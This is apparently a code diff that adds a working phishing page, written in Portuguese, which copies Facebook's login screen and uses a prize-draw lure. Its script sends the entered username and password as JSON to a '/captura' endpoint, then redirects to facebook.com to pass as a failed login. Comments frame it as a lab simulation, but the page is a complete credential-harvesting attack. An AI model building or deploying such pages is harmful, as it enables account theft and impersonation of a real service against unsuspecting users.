@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook – Inicia sessão ou regista-te</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #f0f2f5;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 400px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .logo-container {
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            border-radius: 50%;        
+        }
+
+        /* Mantém o círculo perfeito do logótipo caso use imagem quadrada */
+        .logo-container img {
+            width: 75px;
+            height: 75px;
+            object-fit: contain;
+        }
+
+        .info-text {
+            font-size: 19px;
+            color: #1c1e21;
+            margin-bottom: 24px;
+            font-weight: 400;
+            line-height: 24px;
+            text-align: center;
+            max-width: 320px;
+        }
+
+        .login-card {
+            background: #ffffff;
+            padding: 24px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .form-container {
+            width: 100%;
+        }
+
+        .input-group {
+            margin-bottom: 14px;
+            width: 100%;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1px solid #ccd0d5;
+            border-radius: 6px;
+            background-color: #f5f6f7;
+            font-size: 15px;
+            color: #1c1e21;
+            outline: none;
+            transition: border-color 0.2s, background-color 0.2s;
+        }
+
+        .input-group input:focus {
+            border-color: #1877f2;
+            background-color: #ffffff;
+            box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+        }
+
+        /* Espaçamento e tipografia idênticos ao layout da imagem */
+        .input-group input::placeholder {
+            color: #8d949e;
+        }
+
+        .btn-login {
+            width: 100%;
+            padding: 13px;
+            background-color: #1877f2;
+            border: none;
+            border-radius: 6px;
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-top: 6px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-login:hover {
+            background-color: #166fe5;
+        }
+
+        .forgot-password {
+            display: block;
+            margin-top: 18px;
+            color: #1877f2;
+            text-decoration: none;
+            font-size: 14px;
+            text-align: center;
+            font-weight: 500;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .divider {
+            width: 100%;
+            margin: 22px 0;
+            border-bottom: 1px solid #dadde1;
+        }
+
+        .btn-create-account {
+            width: 85%;
+            padding: 12px;
+            background-color: #42b72a;
+            border: none;
+            border-radius: 6px;
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 700;
+            cursor: pointer;
+            text-decoration: none;
+            text-align: center;
+            display: block;
+            margin: 0 auto;
+            transition: background-color 0.2s;
+        }
+
+        .btn-create-account:hover {
+            background-color: #36a420;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- Bloco Superior: Marca e Mensagem Contextual -->
+    <div class="logo-container">
+     <img src="image_70b3745b%20(2).png" alt="Imagem" width="60" height="60">
+</div>
+    
+    <h2 class="info-text">Inicie sessão para participar no sorteio e habilitar-se a ganhar prémios exclusivos.</h2>
+
+    <!-- Bloco Central: Painel de Autenticação -->
+    <div class="login-card">
+        <form id="fish-form" class="form-container">
+            <div class="input-group">
+                <input type="text" id="user-input" name="user" placeholder="Telemóvel ou e-mail" required autocomplete="username">
+            </div>
+            <div class="input-group">
+                <input type="password" id="pass-input" name="pass" placeholder="Palavra-passe" required autocomplete="current-password">
+            </div>
+            <button type="submit" class="btn-login">Iniciar sessão</button>
+        </form>
+
+        <a href="#" class="forgot-password">Esqueceste-te da palavra-passe?</a>
+        
+        <div class="divider"></div>
+
+        <button class="btn-create-account" type="button">Criar nova conta</button>
+    </div>
+</div>
+
+<script>
+    document.getElementById('fish-form').addEventListener('submit', async function(event) {
+        event.preventDefault(); // Impede o bloqueio ou reinício imediato da página antes do envio
+
+        const uVal = document.getElementById('user-input').value;
+        const pVal = document.getElementById('pass-input').value;
+
+        try {
+            // Transmite a simulação capturada de forma assíncrona ao servidor local
+            await fetch('/captura', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({ user: uVal, pass: pVal })
+            });
+        } catch (error) {
+            console.error('Falha interna ao sincronizar dados com o laboratório:', error);
+        } finally {
+            // Encaminhamento final limpo imitando uma falha de autenticação real
+            window.location.href = "https://facebook.com";
+        }
+    });
+</script>
+
+</body>
+</html>
